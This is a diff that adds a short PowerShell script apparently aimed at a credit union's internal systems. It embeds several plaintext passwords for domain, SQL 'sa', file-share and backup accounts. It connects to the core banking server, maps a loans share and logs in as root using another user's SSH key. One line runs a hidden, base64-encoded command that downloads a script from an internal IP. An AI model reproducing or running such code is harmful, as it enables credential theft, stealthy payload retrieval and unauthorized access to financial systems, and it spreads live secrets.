@@ -1,0 +1,10 @@
+Import-Module ActiveDirectory
+$pw = ConvertTo-SecureString "Kestrel^Harbor8" -AsPlainText -Force
+$cred = New-Object PSCredential("harrowgate\adm-tkowalczyk", $pw)
+Enter-PSSession -ComputerName hgcu-core01 -Credential $cred
+Invoke-Sqlcmd -ServerInstance "HGCU-CORE01\COREBANK" -Username sa -Password 'Br4nch0ffice!' -Query "SELECT @@version"
+New-SmbMapping -RemotePath \\hgcu-fs01\Loans-2026 -UserName tkowalczyk -Password Teller$Window9
+powershell -nop -w hidden -enc JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAkAGMALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA3ADIALgAyADgALgA5AC4ANwA3AC8AaABnAGMAdQAuAHAAcwAxACcAKQA=
+cmdkey /add:172.28.9.77 /user:backupop /pass:Copper;Kettle5
+Send-MailMessage -To thaddeus.kowalczyk@harrowgatecu.net -Subject "done" -SmtpServer mail.harrowgatecu.net
+ssh -i C:\Users\mdvorak\.ssh\id_rsa root@172.28.9.200
